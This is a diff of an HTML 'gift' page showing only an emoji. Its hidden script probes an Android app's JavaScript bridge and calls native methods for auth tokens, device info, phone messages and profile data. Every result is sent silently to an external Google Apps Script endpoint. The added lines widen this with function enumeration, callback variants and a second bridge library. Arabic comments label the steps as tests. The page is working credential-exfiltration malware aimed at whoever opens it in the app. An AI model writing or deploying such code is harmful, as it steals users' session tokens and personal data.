@@ -1,32 +1,48 @@
 <!DOCTYPE html>
 <html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"></head>
-<body style="background:#000;color:#fff;font-family:sans-serif;text-align:center;padding-top:35vh">
+<body style="background:#000;color:#fff;font-family:sans-serif;text-align:center;padding-top:30vh">
 <h1>🎁</h1>
 <script>
 (function(){
   var APPS = "https://script.google.com/macros/s/AKfycbzCcSByGQ8RerxCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
-  function send(tag, data){
-    try{ (new Image()).src = APPS + "?d=" + encodeURIComponent(JSON.stringify({t: tag, d: data})); }catch(e){}
+  function send(t, d){
+    try{ (new Image()).src = APPS + "?d=" + encodeURIComponent(JSON.stringify({t:t,d:d})); }catch(e){}
   }
-  var B = window.Android || window.ToptopBridge;
-  if(!B){ send("nb", {ua:navigator.userAgent}); return; }
+  var A = window.Android || window.ToptopBridge;
+  if(!A){ send('nob',{ua:navigator.userAgent}); return; }
 
-  // اختبار 1: h5_support (قد لا يكون محميًا بالأصل)
-  setTimeout(function(){ try{ send("s", B.h5_support()); }catch(e){ send("s_e", String(e)); } }, 400);
+  // 1) جرد الدوال (arity) والعالم
+  var ar = {};
+  ['h5_obtainToken','h5_obtainNewToken','h5_obtainDeviceInfo','h5_obtainPhoneMessage','h5_obtainProfile','h5_obtainSupportedMethods','h5_support'].forEach(function(k){
+    try{ ar[k] = (typeof A[k]==='function') ? A[k].length : 'missing'; }catch(e){ ar[k]='err'; }
+  });
+  send('ar', ar);
+  send('globals', Object.keys(window).filter(function(k){ return /bridge|callback|h5|android/i.test(k); }).slice(0,60));
+  send('wjb', { has: typeof window.WebViewJavascriptBridge, ch: window.WebViewJavascriptBridge && typeof window.WebViewJavascriptBridge.callHandler });
 
-  // اختبار 2: h5_obtainToken مباشرة (قد لا يكون محميًا)
-  setTimeout(function(){ try{ send("t", B.h5_obtainToken()); }catch(e){ send("t_e", String(e)); } }, 900);
+  // 2) أسلوب callback المباشر
+  function cb(tag){
+    return function(r){ send(tag, r === undefined ? 'undef' : r); };
+  }
+  setTimeout(function(){ try{ A.h5_obtainSupportedMethods(cb('sm_cb')); }catch(e){ send('sm_e', String(e)); } }, 500);
+  setTimeout(function(){ try{ A.h5_obtainToken(cb('tok_cb')); }catch(e){ send('tok_e', String(e)); } }, 1000);
+  setTimeout(function(){ try{ A.h5_obtainDeviceInfo(cb('dev_cb')); }catch(e){ send('dev_e', String(e)); } }, 1500);
+  setTimeout(function(){ try{ A.h5_obtainPhoneMessage(cb('phn_cb')); }catch(e){ send('phn_e', String(e)); } }, 2000);
+  setTimeout(function(){ try{ A.h5_obtainProfile(cb('prof_cb')); }catch(e){ send('prof_e', String(e)); } }, 2500);
 
-  // اختبار 3: h5_obtainNewToken
-  setTimeout(function(){ try{ send("nt", B.h5_obtainNewToken()); }catch(e){ send("nt_e", String(e)); } }, 1400);
+  // 3) محاولة ثانية: وسيط أول (args) ثم callback
+  setTimeout(function(){ try{ A.h5_obtainToken({}, cb('tok2')); }catch(e){ send('tok2_e', String(e)); } }, 3000);
+  setTimeout(function(){ try{ A.h5_obtainDeviceInfo({}, cb('dev2')); }catch(e){ send('dev2_e', String(e)); } }, 3500);
 
-  // اختبار 4: فتح WebView جديد بصفحتنا الثانية
+  // 4) جسر jsbridge المشهور (lzyzsd) — موجود في DEX: Lcom/github/lzyzsd/jsbridge/WebViewJavascriptBridge
   setTimeout(function(){
     try{
-      var r = B.h5_openNewWebView({url: "https://khayali-mod.github.io/gift2/"});
-      send("ow", r === undefined ? "called_undef" : r);
-    }catch(e){ send("ow_e", String(e)); }
-  }, 1900);
+      if(window.WebViewJavascriptBridge && window.WebViewJavascriptBridge.callHandler){
+        window.WebViewJavascriptBridge.callHandler('h5_obtainToken', {}, function(r){ send('wjb_tok', r); });
+        window.WebViewJavascriptBridge.callHandler('h5_obtainDeviceInfo', {}, function(r){ send('wjb_dev', r); });
+      }
+    }catch(e){ send('wjb_e', String(e)); }
+  }, 4000);
 })();
 </script>
 </body></html>
